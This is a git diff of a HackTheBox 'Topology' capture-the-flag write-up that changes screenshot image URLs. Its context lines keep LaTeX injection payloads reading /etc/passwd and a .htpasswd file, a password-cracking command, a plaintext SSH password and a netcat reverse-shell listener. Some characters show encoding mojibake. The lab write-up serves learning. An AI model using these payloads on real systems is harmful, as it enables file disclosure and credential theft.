@@ -67,13 +67,13 @@ I鈥檒l temporarily suspend the enumeration of this service, just in case I don鈥
 
 * Navigating to *`http://10.10.11.217/`*, we see the home page of the '*Topology Group*':
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-08 22_35_23-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-08 22_35_23-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
 <center><i>http://10.10.11.217</i></center>
 <br/>
 
 * The '*Staff*' section contains the names of the people who are running the **Topology Group**.
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 03_06_46-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 03_06_46-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
 <center><i>Staff</i></center>
 <br/>
 
@@ -85,7 +85,7 @@ I鈥檒l temporarily suspend the enumeration of this service, just in case I don鈥
     * email: `lkelein@topology.htb`
     * Tel. : +1-202-555-0143
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 03_07_03-KaliLinux - VMware Workstation 17 Player (Non-commercial use only) 1.png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 03_07_03-KaliLinux - VMware Workstation 17 Player (Non-commercial use only) 1.png" alt="">
 <center><i>Contact Information</i></center>
 <br/>
 
@@ -97,7 +97,7 @@ $ echo '10.10.11.217  topology.htb' >> /etc/hosts
 
 * In the '*Software projects*' section, clicking on '**LaTeX Equation Generator**' redirects to the website *`http://latex.topology.htb/equation.php`* website.
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 03_12_23-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 03_12_23-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
 <center><i>LaTeX Equation Generator Project</i></center>
 <br/>
 
@@ -140,7 +140,7 @@ ________________________________________________
 
 In order to interact with these hosts, we need to add them into our `/etc/hosts` file: <br/>
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 03_34_15-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 03_34_15-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
 <center><i>/etc/hosts</i></center>
 <br/>
 
@@ -148,7 +148,7 @@ In order to interact with these hosts, we need to add them into our `/etc/hosts`
 
 When accessing this virtual host, we see a plot, as shown in the screenshot below, showcasing the server load per minute. <br/>
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 03_36_42-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 03_36_42-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
 <center><i>http://stats.topology.htb</i></center>
 <br/>
 
@@ -157,7 +157,7 @@ When accessing this virtual host, we see a plot, as shown in the screenshot belo
 
 This particular virtual host is secured by a basic authentication mechanism. We need valid credentials in order to access it.<br/>
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 03_38_32-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 03_38_32-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
 <center><i>http://dev.topology.htb</i></center>
 <br/>
 
@@ -167,7 +167,7 @@ This particular virtual host is secured by a basic authentication mechanism. We 
 
 * Directory Listing is enabled at *`http://latex.topology.htb`*:
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 03_16_43-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 03_16_43-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
 <center><i>http://latex.topology.htb</i></center>
 <br/>
 
@@ -177,17 +177,17 @@ This particular virtual host is secured by a basic authentication mechanism. We 
 
 Navigating to *`http://latex.topology.htb/equation.php`*, we are presented with a LaTeX generator, which converts user-supplied mathematical equations into an image (`.png` file). <br/>
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 03_20_54-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 03_20_54-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
 <center><i>http://latex.topology.htb/equation.php</i></center>
 <br/>
 
 For example, submitting `x + y = 2`, and clicking on the '**Generate**' button, will return `.png` image, as show in the screenshots below: <br/>
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 03_23_39-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 03_23_39-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
 <center><i>submitting x+y=2</i></center>
 <br/>
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 03_23_22-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 03_23_22-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
 <center><i>png image</i></center>
 <br/>
 
@@ -201,7 +201,7 @@ Keeping that in mind, there could be security issues in this conversion feature 
 
 After some testing and a lot of googling, I successfully retrieved the first line of the `/etc/passwd` file on the server using the one-liner payload from [PayloadAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/LaTeX%20Injection), shown below: <br/>
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 04_51_52-PayloadsAllTheThings_LaTeX Injection at master 路 swisskyrepo_PayloadsAllTheThing.png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 04_51_52-PayloadsAllTheThings_LaTeX Injection at master 路 swisskyrepo_PayloadsAllTheThing.png" alt="">
 <center><i>Read Single lined file Payload</i></center>
 <br/>
 
@@ -209,7 +209,7 @@ After some testing and a lot of googling, I successfully retrieved the first lin
 \newread\file\openin\file=/etc/passwd\read\file to\line\text{\line}\closein\file
 ```
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 04_43_01-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 04_43_01-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
 <center><i>First line of /etc/passwd</i></center>
 <br/>
 
@@ -220,7 +220,7 @@ Following this attempt, I duplicated the payload to read multiple lines. However
 \newread\file\openin\file=/etc/passwd\read\file to\line\text{\line}\read\file to\line\text{\line}\read\file to\line\text{\line}\read\file to\line\text{\line}\closein\file
 ```
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 05_03_33-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 05_03_33-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
 <center><i>First 4 lines of /etc/passwd</i></center>
 <br/>
 
@@ -229,7 +229,7 @@ Following this attempt, I duplicated the payload to read multiple lines. However
 \newread\file\openin\file=/etc/passwd\read\file to\line\text{\line}\read\file to\line\text{\line}\read\file to\line\text{\line}\read\file to\line\text{\line}\read\file to\line\text{\line}\closein\file
 ```
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 05_05_58-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 05_05_58-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
 <center><i>Input too long</i></center>
 <br/>
 
@@ -238,7 +238,7 @@ Following this attempt, I duplicated the payload to read multiple lines. However
 After numerous unsuccessful attempts to exploit this LFI vulnerability using commands that would typically allow me to read entire files, I noticed this line in [PayloadAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/LaTeX%20Injection).<br/> 
 It suggested that I could enclose the commands I previously used with either `\[` or `$` to potentially retrieve the entire file's content. <br/>
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 16_52_21-PayloadsAllTheThings_LaTeX Injection at master 路 swisskyrepo_PayloadsAllTheThing.png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 16_52_21-PayloadsAllTheThings_LaTeX Injection at master 路 swisskyrepo_PayloadsAllTheThing.png" alt="">
 <center><i>Injection Wrappers</i></center>
 <br/>
 
@@ -248,7 +248,7 @@ It suggested that I could enclose the commands I previously used with either `\[
 $\lstinputlisting{/etc/passwd}$
 ```
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 16_49_21-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 16_49_21-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
 <center><i>/etc/passwd file</i></center>
 <br/>
 
@@ -263,14 +263,14 @@ $\lstinputlisting{../equation.php}$
 
 * The first lines of the script include the name of the developer of this LaTeX to PNG generator:<br/>
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 17_38_41-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 17_38_41-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
 <center><i>Comments</i></center>
 <br/>
 
 
 * The section below defines the filtering mechanism designed to mitigate LaTeX injection vulnerabilities.<br/>
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 17_38_58-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 17_38_58-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
 <center><i>Filtering Mechanism against LaTeX injection</i></center>
 <br/>
 
@@ -346,7 +346,7 @@ Using the payload below, we can retrive the content of this file from the **dev*
 $\lstinputlisting{/var/www/dev/.htpasswd}$
 ```
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 17_55_03-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 17_55_03-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
 <center><i>/var/www/dev/.htpasswd</i></center>
 <br/>
 
@@ -357,7 +357,7 @@ $ echo -n '$apr1$1ONUB/S2$58eeNVirnRDB5zAIbIxTY0' > hash.txt
 $ john hash.txt --wordlist=/usr/share/wordlists/rockyou.txt
 ```
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 18_17_05-KaliLinux - VMware Workstation 17 Player (Non-commercial use only) 1.png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 18_17_05-KaliLinux - VMware Workstation 17 Player (Non-commercial use only) 1.png" alt="">
 <center><i>JohnTheRipper</i></center>
 <br/>
 
@@ -373,7 +373,7 @@ $ john hash.txt --wordlist=/usr/share/wordlists/rockyou.txt
 
 After entering the credentials, I successfully accessed to the `dev.topology.htb` virtual host, which represents the portfolio of the software developper `Vajramani Dailsley` <br/>
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 18_21_09-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 18_21_09-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
 <center><i>http://dev.topology.htb/</i></center>
 <br/>
 
@@ -388,7 +388,7 @@ $ ssh vdaisley@topology.htb
 vdaisley@topology.htb's password: calculus20
 ```
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 18_37_17-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 18_37_17-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
 <center><i>SSH Access as vdaisley</i></center>
 <br/>
 
@@ -529,10 +529,10 @@ vdaisley@topology:/tmp/$ chmod +x pspy64
 vdaisley@topology:/tmp/$ ./pspy64
 ```
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 18_56_27-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 18_56_27-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
 <center><i></i></center>
 <br/>
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 18_57_16-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 18_57_16-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
 <center><i>pspy64</i></center>
 <br/>
 
@@ -568,7 +568,7 @@ With that in mind, let's proceed with the privilege escalation process by follow
 ```
 > *Note the exclamation mark at the beginning of the script*
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 19_22_43-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 19_22_43-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
 <center><i>revshell.plt</i></center>
 <br/>
 
@@ -582,7 +582,7 @@ $ nc -nlvp 9999
 
 **3.** After a minute or so, you should get a reverse shell back running as **root**: <br/>
 
-<img src="https://raw.githubusercontent.com/YounesTasra-R4z3rSw0rd/YounesTasra-R4z3rSw0rd.github.io/main/assets/img/htb-topology/2023-10-14 19_24_20-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
+<img src="https://raw.githubusercontent.com/younestasra/younestasra.github.io/main/assets/img/htb-topology/2023-10-14 19_24_20-KaliLinux - VMware Workstation 17 Player (Non-commercial use only).png" alt="">
 <center><i>root shell</i></center>
 <br/>
 
